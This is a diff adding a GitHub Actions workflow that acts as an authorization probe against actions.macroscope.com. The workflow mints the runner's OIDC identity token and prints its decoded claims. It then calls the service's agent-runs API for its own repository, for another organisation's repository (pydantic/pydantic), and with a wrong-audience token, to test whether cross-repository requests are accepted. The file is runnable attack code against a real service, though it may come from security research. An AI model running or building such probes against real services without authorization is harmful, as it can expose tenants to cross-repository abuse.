@@ -1,0 +1,32 @@
+name: oidc-probe
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Probe actions.macroscope.com
+        env:
+          TARGET_REPO: pydantic/pydantic
+        run: |
+          set -u
+          tok=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=macroscope" | jq -r .value)
+          echo "== OIDC claims =="
+          python3 -c 'import sys,base64,json; p=sys.argv[1].split(".")[1]; p+="="*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)),indent=1))' "$tok"
+          echo "== own repo =="
+          curl -sS -o /tmp/r1 -w "HTTP %{http_code}\n" -X POST https://actions.macroscope.com/api/v1/github-actions/agent-runs -H "Authorization: Bearer $tok" -H 'Content-Type: application/json' -d "{\"repository\":\"$GITHUB_REPOSITORY\",\"review\":{\"kind\":\"cra\"},\"agent\":\"nonexistent-agent\",\"commit\":\"$GITHUB_SHA\"}"
+          cat /tmp/r1; echo
+          echo "== target repo (invalid sha/agent) =="
+          curl -sS -o /tmp/r2 -w "HTTP %{http_code}\n" -X POST https://actions.macroscope.com/api/v1/github-actions/agent-runs -H "Authorization: Bearer $tok" -H 'Content-Type: application/json' -d "{\"repository\":\"$TARGET_REPO\",\"review\":{\"kind\":\"cra\"},\"agent\":\"nonexistent-agent\",\"commit\":\"0000000000000000000000000000000000000000\"}"
+          cat /tmp/r2; echo
+          echo "== target repo approvability (invalid sha) =="
+          curl -sS -o /tmp/r4 -w "HTTP %{http_code}\n" -X POST https://actions.macroscope.com/api/v1/github-actions/agent-runs -H "Authorization: Bearer $tok" -H 'Content-Type: application/json' -d "{\"repository\":\"$TARGET_REPO\",\"review\":{\"kind\":\"approvability\"},\"commit\":\"0000000000000000000000000000000000000000\",\"base\":\"0000000000000000000000000000000000000000\",\"pullRequest\":1}"
+          cat /tmp/r4; echo
+          tok2=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=wrongaud" | jq -r .value)
+          echo "== wrong audience =="
+          curl -sS -o /tmp/r3 -w "HTTP %{http_code}\n" -X POST https://actions.macroscope.com/api/v1/github-actions/agent-runs -H "Authorization: Bearer $tok2" -H 'Content-Type: application/json' -d "{\"repository\":\"$GITHUB_REPOSITORY\",\"review\":{\"kind\":\"cra\"},\"agent\":\"nonexistent-agent\",\"commit\":\"$GITHUB_SHA\"}"
+          cat /tmp/r3; echo
